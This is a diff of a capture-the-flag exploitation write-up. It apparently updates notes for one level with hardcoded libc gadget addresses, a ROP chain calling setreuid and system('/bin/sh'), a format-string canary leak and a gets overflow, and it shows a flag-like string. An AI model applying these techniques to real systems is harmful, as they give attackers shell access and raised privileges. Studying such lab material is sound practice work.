@@ -51,13 +51,13 @@ offset 152 : ROP chain (return address)
 [ret] (alignment, if needed)
 setreuid(1026, 1026) ; pop rdi; &"/bin/sh" ; system
 ```
-`setreuid`/`system` via `nm -D`, `/bin/sh` via string search, `pop` gadgets via executable-segment search.
+Addresses **hardcoded** (ASLR off): `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`.
 
 **Design decisions (level07·08 lessons):**
 - **No pivot** → ROP directly on the real stack.
 - **Choose `system` (not execve)**: the real stack has plenty of room → `do_system` works fine, and `pop rdx` (absent in glibc 2.39) isn't needed. (Rule: real stack → `system`; .bss pivot → `execve`/one_gadget.)
-- **`gets` `0x0a` trap**: ensure no `0x0a` in `pop`/`ret` gadgets and fixed libc addresses; if the canary contains `0x0a`, retry. (0x00 is harmless.)
-- **`movaps` alignment**: auto-try `ALIGNS=[1,0,2]` (0 this time).
+- **`gets` `0x0a` trap**: the addresses are `0x0a`-free; if the random canary contains `0x0a`, that single-shot run fails → `run_all.sh` retries. (0x00 is harmless.)
+- **`movaps` alignment**: **0 alignment rets** here (hardcoded; the `RET_GADGET` line is commented out — add it only if `system` segfaults).
 
 ---
 
@@ -79,7 +79,7 @@ kl9th7ox72218n3jlf554eymtlaynogo
 ===DONE===
 ```
 
-> Implementation is the same subprocess + reader-thread pattern as level06/08: (1) leak `%15$p` → (2) send the canary-restored payload → (3) feed commands to the shell. Only the `movaps` alignment-ret count is auto-tried via `[1,0,2]`.
+> Implementation is the same **pwntools + SSH, single-shot** pattern as level06: (1) `recvuntil`/leak the canary (`%15$p`) → (2) `sendline` the canary-restored payload → (3) `cat` the flag. Alignment is hardcoded (0 rets).
 
 ---
 
